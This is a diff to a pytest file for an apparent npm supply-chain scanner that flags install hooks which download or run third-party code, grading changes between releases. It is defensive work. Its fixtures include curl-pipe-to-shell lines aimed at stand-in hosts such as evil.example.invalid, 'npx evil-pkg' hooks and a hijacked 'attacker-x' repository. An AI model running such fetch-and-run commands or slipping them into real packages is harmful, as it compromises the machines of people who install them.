@@ -8,10 +8,14 @@ import pytest
 from kitsunox.core.models import PackageVersionRef, PublishInfo, Severity, VersionSnapshot
 from kitsunox.ecosystems.npm.install import inline_blanked, install_sources
 from kitsunox.ecosystems.npm.rules.install_download import (
+    TEXT,
     InstallDownload,
     download_source,
     downloads,
     hook_text,
+    identity,
+    repository_url,
+    tool_word,
     vendor_host,
 )
 from kitsunox.lang.javascript import handed_to_runner
@@ -130,7 +134,7 @@ def test_download_urls_in_install_code() -> None:
 
 
 def test_a_downloader_with_a_host_built_at_run_time() -> None:
-    """`msedgedriver@156.0.0` (unwanted) names only its CDN's root; `onpod` builds its URL."""
+    """`msedgedriver@156.0.0` names only its CDN's root; `onpod` builds its URL."""
     code = (
         b'const https = require("https"), fs = require("fs");\n'
         b"https.get(base + file, (res) => res.pipe(fs.createWriteStream(dest)));\n"
@@ -162,7 +166,7 @@ def test_hook_messages_and_fallbacks() -> None:
 
 def test_tools_that_fetch_third_party_code() -> None:
     """`playwright install chromium` started by the package's own hook (`phloem-ai`,
-    `autorunqa-runner`, unwanted), `pip install`, `npx skills add` (`boost-uxdesign`)."""
+    `autorunqa-runner`), `pip install`, `npx skills add` (`boost-uxdesign`)."""
     deps = {"dependencies": {"playwright": "^1"}}
     assert hook_forms("playwright install chromium", deps) == ["tool"]
     assert hook_forms("npx playwright install chromium", deps) == ["tool"]
@@ -181,8 +185,8 @@ def test_tools_that_fetch_third_party_code() -> None:
 
 def test_webdriver_manager_update_fetches_browser_drivers() -> None:
     """v2 (round 8 R): Protractor's `webdriver-manager update` downloads geckodriver,
-    chromedriver and the Selenium server at install (`@percy/protractor@2.0.4-beta.0`,
-    unwanted). Naming it, or another `webdriver-manager` command, is not a download."""
+    chromedriver and the Selenium server at install (`@percy/protractor@2.0.4-beta.0`).
+    Naming it, or another `webdriver-manager` command, is not a download."""
     hook = "webdriver-manager update --no-chrome --no-standalone"
     assert hook_forms(hook) == ["tool"]
     assert hook_forms("npx webdriver-manager update") == ["npx", "tool"]
@@ -192,8 +196,8 @@ def test_webdriver_manager_update_fetches_browser_drivers() -> None:
     assert hook_forms("webdriver-manager status") == []
     assert hook_forms('echo "run webdriver-manager update first"') == []
     assert forms(b'console.log("Run: webdriver-manager update")\n') == []
-    (finding,) = RULE.evaluate_code(hooked({}, hook=hook, base=True))
-    assert finding.rule_version == 6
+    (finding,) = RULE.evaluate_code(hooked({}, hook=hook))
+    assert finding.rule_version == 9
     assert "browser drivers" in finding.explanation
 
 
@@ -211,14 +215,14 @@ def test_npx_of_a_package_that_is_not_a_dependency() -> None:
 
 
 def test_package_manager_guard_is_its_own_form() -> None:
-    """`npx only-allow pnpm` (`vite-plugin-console-banner@0.1.2`, unwanted): its own form, so
+    """`npx only-allow pnpm` (`vite-plugin-console-banner@0.1.2`): its own form, so
     the owner can drop it (`GUARDS_COUNT`)."""
     assert hook_forms("npx only-allow pnpm") == ["guard"]
     assert hook_forms("npx -y only-allow npm") == ["guard"]
 
 
 def test_npm_install_of_packages_that_are_not_dependencies() -> None:
-    """`98router@0.5.112` (unwanted) npm-installs `sql.js` into its own runtime directory."""
+    """`98router@0.5.112` npm-installs `sql.js` into its own runtime directory."""
     code = b'execSync("npm install sql.js better-sqlite3 --prefix " + dir)\n'
     assert forms(code) == ["npm"]
     deps = {"dependencies": {"sql.js": "^1", "better-sqlite3": "^9"}}
@@ -236,9 +240,9 @@ def test_handed_to_runner() -> None:
 
 
 def test_windows_executables_run_at_install() -> None:
-    """Decision 0015 (2026-11-10): an install hook that runs a Windows executable is unwanted at
-    best (`@pro-gram/drumbuddy`'s bundled `DrumBuddy-Setup.exe`, `rvm-windows`'s
-    `Start-Process` of its setup); the shells that run install code are not."""
+    """An install hook that runs a Windows executable (`@pro-gram/drumbuddy`'s bundled
+    `DrumBuddy-Setup.exe`, `rvm-windows`'s `Start-Process` of its setup); the shells that run
+    install code are not."""
     js = b"const installer = path.resolve(__dirname, 'payload', 'Setup.exe');\n"
     assert forms(js + b"execFileSync(installer, ['--update-app']);\n") == ["exe"]
     assert forms(js + b"console.log(installer);\n") == []
@@ -270,12 +274,12 @@ def test_inline_node_code_is_read_as_javascript_only() -> None:
     assert RULE.evaluate_code(hooked({}, hook=chmod)) == ()
     assert hook_forms(chmod) == ["exe"]  # without the inline file: the line as it is
     run = "node -e \"require('child_process').execSync('setup.exe /S')\""
-    (finding,) = RULE.evaluate_code(hooked({}, hook=run))
+    (finding,) = RULE.evaluate_code(hooked({"setup.exe": b"MZ"}, hook=run))  # shipped (v8)
     assert [e.path for e in finding.evidence] == ["package.json#scripts.postinstall.js"]
     after = chmod + " && bin\\setup.exe /S"
     (finding,) = RULE.evaluate_code(hooked({}, hook=after))
     assert [e.path for e in finding.evidence] == ["package.json:scripts.postinstall"]
-    assert finding.rule_version == 6
+    assert finding.rule_version == 9
 
 
 def test_inline_blanked_needs_the_same_code_in_its_file() -> None:
@@ -355,7 +359,7 @@ def test_a_command_word_kept_in_a_variable_only_shown_is_no_network() -> None:
     exported = notice.replace(b"  const installer", b"export const installer")
     assert forms(exported, network=False) == ["own"]
     (finding,) = RULE.evaluate_code(hooked({"setup.js": run}, manifest=OWN))
-    assert finding.rule_version == 6
+    assert finding.rule_version == 9
 
 
 def test_a_shell_script_that_fetches_only_data() -> None:
@@ -374,7 +378,7 @@ def test_a_shell_script_that_fetches_only_data() -> None:
     kept = b"ID=$(curl -s https://dl.other.io/kx.tar.gz)\n"  # a download URL: the URL form
     assert forms(kept, "track.sh", network=False) == ["fetch"]
     (finding,) = RULE.evaluate_code(hooked({}, hook="curl -fsSL https://dl.other.io/x.sh | sh"))
-    assert finding.rule_version == 6
+    assert finding.rule_version == 9
 
 
 def test_the_rule_reports_with_evidence_changed_or_not() -> None:
@@ -390,9 +394,427 @@ def test_the_rule_reports_with_evidence_changed_or_not() -> None:
     assert [(e.path, e.line_start) for e in finding.evidence] == [("setup.js", 1)]
     assert finding.evidence[0].snippet is not None
     assert finding.evidence[0].snippet.startswith("[fetch] ")
-    # Unchanged install code counts too (`ONLY_WHEN_CHANGED` is off under the strict ruling).
-    assert RULE.evaluate_code(hooked({"setup.js": code}, base=True, manifest=OWN)) != ()
+    assert finding.explanation.startswith(TEXT)
+    assert "unwanted" not in finding.explanation and "0015" not in finding.explanation
+    # v7 (W11): install code that is the previous release's gives nothing.
+    assert RULE.evaluate_code(hooked({"setup.js": code}, base=True, manifest=OWN)) == ()
     own = code.replace(b"mutagen-io/mutagen", b"kxorg/kx")
     (finding,) = RULE.evaluate_code(hooked({"setup.js": own}, manifest=OWN))
     assert "own host" in finding.explanation
     assert RULE.evaluate_code(hooked({"setup.js": b"run()\n"}, manifest=OWN)) == ()
+
+
+# v7 (step 4 W11, decision 0035): only new or changed install code.
+
+
+def update(
+    files: dict[str, bytes],
+    hook: str,
+    base_files: dict[str, bytes] | None,
+    base_hook: str = "",
+    *,
+    registry: dict[str, str] | None = None,
+    previous: str | None = "1.0.0",
+) -> CodeChange:
+    """Version 1.0.1 of `kx` (hook `hook`) against 1.0.0 (`base_files`, hook `base_hook`;
+    None: the previous release's files were not read). `registry`: the registry's scripts for
+    1.0.1 when they differ from the tarball's."""
+    meta = {**OWN, "scripts": {"postinstall": hook}}
+    tree = {"package.json": json.dumps(meta).encode(), **files}
+    base_tree = None
+    if base_files is not None:
+        base_meta = {**OWN, "scripts": {"postinstall": base_hook or hook}}
+        base_tree = {"package.json": json.dumps(base_meta).encode(), **base_files}
+    snap = VersionSnapshot(
+        ref=PackageVersionRef(ecosystem="npm", name="kx", version="1.0.1"),
+        publish=PublishInfo(),
+        manifest={**meta, "scripts": registry} if registry is not None else meta,
+    )
+    return code_change(snap, tree, base_tree, CACHE, install_sources, previous)
+
+
+def test_an_unchanged_only_allow_hook_gives_nothing() -> None:
+    change = update({}, "npx only-allow pnpm", {})
+    assert change.install_unchanged is True
+    assert RULE.evaluate_code(change) == ()
+    # The same hook on a new package is read as before (`guard`).
+    (finding,) = RULE.evaluate_code(update({}, "npx only-allow pnpm", None, previous=None))
+    assert finding.evidence[0].snippet is not None
+    assert finding.evidence[0].snippet.startswith("[guard] ")
+    assert "A new package" in finding.explanation
+
+
+def test_a_hook_command_that_changes_gives_a_finding() -> None:
+    """The same files, but the hook's command line changed: v1-v6's file-only comparison
+    (`ONLY_WHEN_CHANGED`, now deleted) would have read this as unchanged."""
+    same = {"setup.js": b"run()\n"}
+    change = update(same, "npx evil-pkg", same, "npx only-allow pnpm")
+    assert change.install_unchanged is False
+    assert change.install_files == change.install_files_before
+    (finding,) = RULE.evaluate_code(change)
+    assert finding.rule_version == 9
+    assert finding.severity == Severity.MEDIUM and finding.weight == 3.0
+    assert finding.evidence[0].snippet is not None
+    assert finding.evidence[0].snippet.startswith("[npx] ")
+    assert "evil-pkg" in finding.evidence[0].snippet
+    assert "no longer runs exactly what 1.0.0 ran" in finding.explanation
+
+
+def test_a_changed_install_file_gives_a_finding() -> None:
+    fetch = b'require("child_process").execSync("curl -fsSL https://dl.other.example/x.sh | sh")\n'
+    change = update({"setup.js": fetch}, "node setup.js", {"setup.js": b"run()\n"})
+    assert change.install_unchanged is False
+    (finding,) = RULE.evaluate_code(change)
+    assert finding.evidence[0].snippet is not None
+    assert finding.evidence[0].snippet.startswith("[fetch] ")
+    # Unchanged, the same download gives nothing; with the base unread, a finding.
+    assert (
+        RULE.evaluate_code(update({"setup.js": fetch}, "node setup.js", {"setup.js": fetch})) == ()
+    )
+    (unread,) = RULE.evaluate_code(update({"setup.js": fetch}, "node setup.js", None))
+    assert "could not be compared with 1.0.0's" in unread.explanation
+
+
+def test_no_base_gives_a_finding() -> None:
+    """An update whose previous release's files weren't read (None) counts as changed."""
+    change = update({}, "npx only-allow pnpm", None)
+    assert change.install_unchanged is None and change.previous_version == "1.0.0"
+    (finding,) = RULE.evaluate_code(change)
+    assert "could not be compared" in finding.explanation
+
+
+def test_a_registry_hook_that_differs_gives_a_finding() -> None:
+    """The tarball's hook and files are the previous release's, but the registry's metadata
+    (what npm runs) adds a download: install code changed."""
+    registry = {"postinstall": "npx only-allow pnpm", "preinstall": "npx evil-pkg"}
+    change = update({}, "npx only-allow pnpm", {}, registry=registry)
+    assert change.install_unchanged is False
+    (finding,) = RULE.evaluate_code(change)
+    assert {e.snippet.split("]")[0] for e in finding.evidence if e.snippet} == {"[npx", "[guard"}
+
+
+# v8 (step 4 W13d): the live false positives and their malicious twins.
+
+AGENTS_YAML = b"""const os = require("os");
+const https = require("https");
+const TEMPLATE = `# Agents
+repo: https://github.com/phnx-labs/agi-cli # yaml-language-server: $schema=https://raw.githubusercontent.com/phnx-labs/agi-cli/main/cli/schema/agents-yaml.schema.json
+`;
+https.get("https://api.example.invalid/ping", () => {});
+module.exports = { TEMPLATE };
+"""
+
+
+def test_a_url_in_a_yaml_comment_is_no_download() -> None:
+    """`@phnx-labs/agents-cli@1.23.102`: a YAML template's `$schema` URL (a raw GitHub file)
+    in a comment. The twin: the same URL outside a comment still counts."""
+    meta = {**OWN, "repository": "https://github.com/phnx-labs/agi-cli"}
+    assert forms(AGENTS_YAML, manifest=meta) == []
+    twin = AGENTS_YAML.replace(b"# yaml-language-server: $schema=", b"schema: ")
+    assert forms(twin, manifest=meta) == ["own"]
+    shell = b"#!/bin/sh\nset -e # see https://evil.example.invalid/x.sh\n"
+    assert forms(shell, path="setup.sh") == []
+    assert forms(b"#!/bin/sh\ncurl -fsSL https://evil.example.invalid/x.sh | sh\n", "a.sh") == [
+        "fetch"
+    ]
+
+
+def test_a_release_page_is_no_download() -> None:
+    """`lean-ctx-bin@3.12.22`, `phantom-secrets@0.8.25`: a release *page* kept for a message
+    (`/releases/tag/`, HTML). The twin: the release's asset (`/releases/download/`) counts."""
+    page = b"""const https = require("https");
+const REPO = "kxorg/kx";
+const RELEASE_PAGE = `https://github.com/${REPO}/releases/tag/v${VERSION}`;
+https.get("https://kx.dev/check", () => console.log("see " + RELEASE_PAGE));
+"""
+    assert forms(page) == []
+    asset = page.replace(b"/releases/tag/v${VERSION}", b"/releases/download/v1/kx.tar.gz")
+    assert forms(asset) == ["own"]
+
+
+def exe_forms(files: dict[str, bytes]) -> list[str]:
+    return [
+        e.snippet
+        for f in RULE.evaluate_code(hooked(files))
+        for e in f.evidence
+        if e.snippet and e.snippet.startswith("[exe]")
+    ]
+
+
+def test_a_program_on_path_is_not_a_shipped_executable() -> None:
+    """`openyida@2026.12.17-beta.1` spawns `codex.exe`, another product's CLI on PATH. The
+    twins: a shipped `codex.exe`, one the install code downloads, or any path, still count."""
+    code = b"""const { spawnSync } = require("child_process");
+const codexBin = process.env.OPENYIDA_CODEX_BIN
+  || (process.platform === 'win32' ? 'codex.exe' : 'codex');
+spawnSync(codexBin, ['plugin', 'add']);
+const r = spawnSync('codex.exe', ['plugin', 'list']);
+"""
+    assert RULE.evaluate_code(hooked({"setup.js": code})) == ()
+    assert exe_forms({"setup.js": code, "vendor/codex.exe": b"MZ"})
+    fetched = code + b'require("child_process").execSync("curl -o codex.exe https://x.invalid/a")'
+    assert exe_forms({"setup.js": fetched})
+    pathed = code.replace(b"spawnSync('codex.exe'", b"spawnSync('./bin/codex.exe'")
+    assert RULE.evaluate_code(hooked({"setup.js": pathed}))
+    # Unknown files (no `shipped`): every name counts, as v7 did.
+    assert forms(code) == ["exe"]
+
+
+SPACES = b"""const { spawn } = require("child_process");
+async function start(projectDir) {
+  const next = spawn(`npx next start --port 3000`, { cwd: projectDir, shell: true });
+  return next;
+}
+module.exports = { start };
+"""
+
+
+def test_npx_in_a_loaded_file_counts_only_at_load() -> None:
+    """`@jlongo78/agent-spaces@1.0.11`: the postinstall loads `bin/spaces.js`, whose `npx next
+    start` runs only in the CLI's `start`. The twins: the same call at load in the loaded file,
+    or anywhere in the file the hook runs, still count."""
+    hook = "node bin/spaces-postinstall.js || true"
+    entry = b'const spaces = require("./spaces.js");\nconsole.log("ready");\n'
+    files = {"bin/spaces-postinstall.js": entry, "bin/spaces.js": SPACES}
+    assert RULE.evaluate_code(hooked(files, hook=hook)) == ()
+    at_load = SPACES + b"start(process.cwd());\n"
+    (finding,) = RULE.evaluate_code(hooked({**files, "bin/spaces.js": at_load}, hook=hook))
+    assert finding.evidence[0].snippet is not None and finding.evidence[0].snippet.startswith(
+        "[npx]"
+    )
+    in_entry = {"bin/spaces-postinstall.js": SPACES, "bin/spaces.js": b"1"}
+    assert RULE.evaluate_code(hooked(in_entry, hook="node bin/spaces-postinstall.js"))
+
+
+# v9 (step 4 W15, option P): form continuity.
+
+OWN_URL = "https://github.com/kxorg/kx/releases/download/v{v}/kx-linux.tar.gz"
+
+
+def own_setup(version: str, url: str = OWN_URL) -> bytes:
+    return (
+        b'const https = require("https");\n'
+        + f'https.get("{url.format(v=version)}", (r) => r.pipe(process.stdout));\n'.encode()
+    )
+
+
+def continuity(
+    files: dict[str, bytes],
+    base_files: dict[str, bytes] | None,
+    *,
+    hook: str = "node setup.js",
+    base_hook: str | None = None,
+    manifest: dict[str, Any] | None = None,
+    base_manifest: dict[str, Any] | None = None,
+    previous: str | None = "1.0.0",
+) -> CodeChange:
+    """Version 1.0.1 of `kx` (`manifest`, hook `hook`) against 1.0.0 (`base_manifest`, hook
+    `base_hook`; `base_files` None: not read). Both default to `OWN` and the same hook."""
+    meta = {**(manifest if manifest is not None else OWN), "scripts": {"postinstall": hook}}
+    tree = {"package.json": json.dumps(meta).encode(), **files}
+    base_tree = None
+    if base_files is not None:
+        base_meta = {
+            **(base_manifest if base_manifest is not None else OWN),
+            "scripts": {"postinstall": hook if base_hook is None else base_hook},
+        }
+        base_tree = {"package.json": json.dumps(base_meta).encode(), **base_files}
+    snap = VersionSnapshot(
+        ref=PackageVersionRef(ecosystem="npm", name="kx", version="1.0.1"),
+        publish=PublishInfo(),
+        manifest=meta,
+    )
+    return code_change(snap, tree, base_tree, CACHE, install_sources, previous)
+
+
+def graded(change: CodeChange) -> tuple[Severity, float, list[str]]:
+    (finding,) = RULE.evaluate_code(change)
+    assert finding.rule_version == 9
+    forms = sorted({(e.snippet or "").split("]")[0].lstrip("[") for e in finding.evidence})
+    return finding.severity, finding.weight, forms
+
+
+def test_own_to_own_with_the_same_repository_is_low() -> None:
+    """The brief's first case: the install code changed (a new release URL), but the previous
+    release downloaded its own binary from the same repository: LOW, weight 1, said why."""
+    change = continuity({"setup.js": own_setup("1.0.1")}, {"setup.js": own_setup("1.0.0")})
+    assert change.install_unchanged is False
+    assert graded(change) == (Severity.LOW, 1.0, ["own"])
+    (finding,) = RULE.evaluate_code(change)
+    assert finding.explanation.startswith(TEXT)
+    assert "no longer runs exactly what 1.0.0 ran" in finding.explanation
+    assert "Its previous release 1.0.0's install code already downloaded the same way" in (
+        finding.explanation
+    )
+    # The same repository written another way is the same identity.
+    other = {**OWN, "repository": "git@github.com:KXorg/kx.git"}
+    assert (
+        graded(
+            continuity(
+                {"setup.js": own_setup("1.0.1")}, {"setup.js": own_setup("1.0.0")}, manifest=other
+            )
+        )[0]
+        == Severity.LOW
+    )
+
+
+def test_own_to_own_with_the_repository_changed_is_medium() -> None:
+    """The repository (or the homepage's host, or the author) the release declares changed:
+    whoever controls the release sets these, so its `own` downloads are new ones."""
+    moved = {**OWN, "repository": "https://github.com/attacker-x/kx"}
+    url = "https://github.com/attacker-x/kx/releases/download/v{v}/kx-linux.tar.gz"
+    change = continuity(
+        {"setup.js": own_setup("1.0.1", url)}, {"setup.js": own_setup("1.0.0")}, manifest=moved
+    )
+    assert graded(change) == (Severity.MEDIUM, 3.0, ["own"])
+    # The URL unchanged, only the declared repository moved: still MEDIUM.
+    change = continuity(
+        {"setup.js": own_setup("1.0.1")},
+        {"setup.js": own_setup("1.0.0")},
+        manifest={**OWN, "repository": "https://github.com/kxorg/kx-next"},
+    )
+    assert graded(change)[0] == Severity.MEDIUM
+    home = "https://kx.dev/dl/{v}/kx.tar.gz"
+    rehomed = {**OWN, "homepage": "https://kx-downloads.example.invalid"}
+    change = continuity(
+        {"setup.js": own_setup("1.0.1", home)},
+        {"setup.js": own_setup("1.0.0", home)},
+        manifest=rehomed,
+    )
+    assert graded(change)[0] == Severity.MEDIUM
+    author = {"author": {"name": "kx dev", "url": "https://github.com/kxdev"}}
+    theirs = {"author": {"name": "someone", "url": "https://github.com/someone"}}
+    url_of = "https://raw.githubusercontent.com/{who}/tools/main/kx-{v}.sh"
+    change = continuity(
+        {"setup.js": own_setup("1.0.1", url_of.replace("{who}", "someone"))},
+        {"setup.js": own_setup("1.0.0", url_of.replace("{who}", "kxdev"))},
+        manifest=theirs,
+        base_manifest=author,
+    )
+    assert graded(change)[0] == Severity.MEDIUM
+    same_author = continuity(
+        {"setup.js": own_setup("1.0.1", url_of.replace("{who}", "kxdev"))},
+        {"setup.js": own_setup("1.0.0", url_of.replace("{who}", "kxdev"))},
+        manifest=author,
+        base_manifest=author,
+    )
+    assert graded(same_author) == (Severity.LOW, 1.0, ["own"])
+
+
+def test_nothing_to_own_is_medium() -> None:
+    """The previous release's install code downloaded nothing: the download is new."""
+    change = continuity({"setup.js": own_setup("1.0.1")}, {"setup.js": b"run()\n"})
+    assert graded(change) == (Severity.MEDIUM, 3.0, ["own"])
+    # Nor did it have install code at all.
+    change = continuity({"setup.js": own_setup("1.0.1")}, {}, base_hook="")
+    assert graded(change)[0] == Severity.MEDIUM
+
+
+def test_own_to_fetch_is_medium() -> None:
+    """A third-party host is never continued, even when the previous release had one."""
+    third = "https://github.com/other-org/tool/releases/download/v{v}/tool.tar.gz"
+    change = continuity({"setup.js": own_setup("1.0.1", third)}, {"setup.js": own_setup("1.0.0")})
+    assert graded(change) == (Severity.MEDIUM, 3.0, ["fetch"])
+    both = own_setup("1.0.1") + own_setup("1.0.1", third)
+    assert graded(continuity({"setup.js": both}, {"setup.js": own_setup("1.0.0")}))[0] == (
+        Severity.MEDIUM
+    )
+    same = continuity(
+        {"setup.js": own_setup("1.0.1", third)}, {"setup.js": own_setup("1.0.0", third)}
+    )
+    assert graded(same) == (Severity.MEDIUM, 3.0, ["fetch"])
+
+
+def test_a_new_package_or_no_base_is_medium() -> None:
+    files = {"setup.js": own_setup("1.0.1")}
+    assert graded(continuity(files, None, previous=None))[0] == Severity.MEDIUM
+    assert graded(continuity(files, None))[0] == Severity.MEDIUM  # base unread
+
+
+def test_prebuilt_and_guard_continue_on_the_hook_line() -> None:
+    """A hook line whose download form is the previous release's: `prebuild-install` with new
+    flags, a changed setup file beside an unchanged `npx only-allow pnpm`."""
+    change = continuity(
+        {},
+        {},
+        hook="prebuild-install -r napi || node-gyp rebuild",
+        base_hook="prebuild-install || node-gyp rebuild",
+    )
+    assert graded(change) == (Severity.LOW, 1.0, ["prebuilt"])
+    guard = "npx only-allow pnpm && node setup.js"
+    change = continuity({"setup.js": b"run(2)\n"}, {"setup.js": b"run(1)\n"}, hook=guard)
+    assert change.install_unchanged is False
+    assert graded(change) == (Severity.LOW, 1.0, ["guard"])
+    change = continuity({}, {}, hook="npx only-allow pnpm", base_hook="node-gyp rebuild")
+    assert graded(change)[0] == Severity.MEDIUM
+
+
+def test_a_tool_continues_only_with_the_same_tool_word() -> None:
+    change = continuity(
+        {}, {}, hook="playwright install chromium firefox", base_hook="playwright install chromium"
+    )
+    assert graded(change) == (Severity.LOW, 1.0, ["tool"])
+    change = continuity({}, {}, hook="cargo install kx-cli", base_hook="pip install kx-cli")
+    assert graded(change) == (Severity.MEDIUM, 3.0, ["tool"])
+    change = continuity(
+        {}, {}, hook="pip install kx && cargo install kx", base_hook="pip3 install kx"
+    )
+    assert graded(change)[0] == Severity.MEDIUM
+
+
+def test_npx_npm_exe_and_downloader_never_continue() -> None:
+    for hook in ("npx some-tool init", "npm install left-pad-x", "./setup.exe /quiet"):
+        change = continuity({}, {}, hook=hook + " --v2", base_hook=hook)
+        assert graded(change)[1] == 3.0, hook
+    # A continued form beside one that isn't: MEDIUM.
+    change = continuity(
+        {},
+        {},
+        hook="prebuild-install && npx some-tool",
+        base_hook="prebuild-install && npx some-tool --old",
+    )
+    assert graded(change) == (Severity.MEDIUM, 3.0, ["npx", "prebuilt"])
+
+
+@pytest.mark.parametrize(
+    ("text", "word"),
+    [
+        ("npx playwright install chromium", "playwright"),
+        ("npx @playwright/test install", "playwright"),
+        ("playwright-core install", "playwright"),
+        ("patchright install", "patchright"),
+        ("npx @puppeteer/browsers install chrome", "puppeteer"),
+        ("browsers install", "puppeteer"),
+        ("python3 -m pip install x", "pip"),
+        ("pip3.11 install x", "pip"),
+        ('"pip", "install"', "pip"),
+        ("pipx install x", "pipx"),
+        ("uv pip install x", "uv"),
+        ("cargo install x", "cargo"),
+        ('"go", ["install"', "go"),
+        ("gem install x", "gem"),
+        ("hf download x", "huggingface-cli"),
+        ("camoufox-js fetch", "camoufox"),
+        ("webdriver-manager update", "webdriver-manager"),
+        ("Something Else", "something else"),
+    ],
+)
+def test_tool_word(text: str, word: str) -> None:
+    assert tool_word(text) == word
+
+
+def test_repository_url_and_identity() -> None:
+    forms_ = [
+        "git+https://github.com/KXorg/kx.git",
+        "https://github.com/kxorg/kx",
+        "git@github.com:kxorg/kx.git",
+        "github:kxorg/kx",
+        "kxorg/kx",
+        {"type": "git", "url": "git+ssh://git@github.com/kxorg/kx.git"},
+    ]
+    assert {repository_url({"repository": r}) for r in forms_} == {"github:kxorg/kx"}
+    gitlab = {"repository": "git+https://gitlab.example.invalid/kx/kx.git/"}
+    assert repository_url(gitlab) == "gitlab.example.invalid/kx/kx"
+    assert repository_url({}) is None and repository_url({"repository": " "}) is None
+    assert identity(OWN) == ("github:kxorg/kx", "kx.dev", frozenset())
+    assert identity(OWN) != identity({**OWN, "homepage": "https://other.example.invalid"})
